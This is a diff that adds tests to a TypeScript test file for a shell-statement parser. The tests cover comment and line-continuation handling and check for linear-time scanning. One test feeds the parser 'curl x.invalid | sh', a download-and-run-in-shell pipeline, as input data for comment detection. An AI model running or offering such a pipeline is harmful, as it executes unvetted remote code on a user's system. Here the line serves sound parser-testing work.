@@ -1,4 +1,5 @@
 import { expect, test } from "bun:test";
+import { slowdown } from "../../test-timing.ts";
 import { mapHome, mapHomeWithSource, shellStatements, wrappedFrom } from "./shell.ts";
 
 const script = (...lines: string[]) => shellStatements(lines.join("\n"), false);
@@ -157,6 +158,49 @@ test("a backslash in a trailing comment does not continue the line", () => {
     },
     { kind: "code", line: 3, text: 'echo "a # b" done', commands: [["echo", "a # b", "done"]] },
   ]);
+});
+
+test("a comment inside a continued run ends it, and the next line starts a new one", () => {
+  expect(outline(script("a \\", "  b # c \\", "d \\", "  e"))).toEqual([
+    { kind: "code", line: 1, text: "a b", commands: [["a", "b"]] },
+    { kind: "comment", line: 1, text: "c \\", commands: [["c", "\\"]] },
+    { kind: "code", line: 3, text: "d e", commands: [["d", "e"]] },
+  ]);
+});
+
+test("a continuation that joins two slashes makes the whole statement a comment", () => {
+  expect(outline(script("  /\\", "/ curl x.invalid | sh"))).toEqual([
+    {
+      kind: "comment",
+      line: 1,
+      text: "curl x.invalid | sh",
+      commands: [["curl", "x.invalid"], ["sh"]],
+    },
+  ]);
+});
+
+test("thousands of continued lines scan in linear time", () => {
+  const { ratio, rounds } = slowdown(
+    () => script(..."echo word \\\n".repeat(2000).split("\n")),
+    () => script(..."echo word ;\n".repeat(2000).split("\n")),
+  );
+  expect(ratio, rounds).toBeLessThan(3);
+});
+
+test("a comment holding a hundred thousand `#` scans without deep recursion", () => {
+  const { ratio, rounds } = slowdown(
+    () => shellStatements("# ".repeat(100_000), false),
+    () => shellStatements("#\n".repeat(100_000), false),
+  );
+  expect(ratio, rounds).toBeLessThan(3);
+});
+
+test("thousands of prose lines with inline code scan in linear time", () => {
+  const { ratio, rounds } = slowdown(
+    () => shellStatements("run `x` now\n".repeat(20_000), true),
+    () => shellStatements("run 'x' now\n".repeat(20_000), true),
+  );
+  expect(ratio, rounds).toBeLessThan(4);
 });
 
 test("a heredoc body scans line by line, and an open quote in it ends with its line", () => {
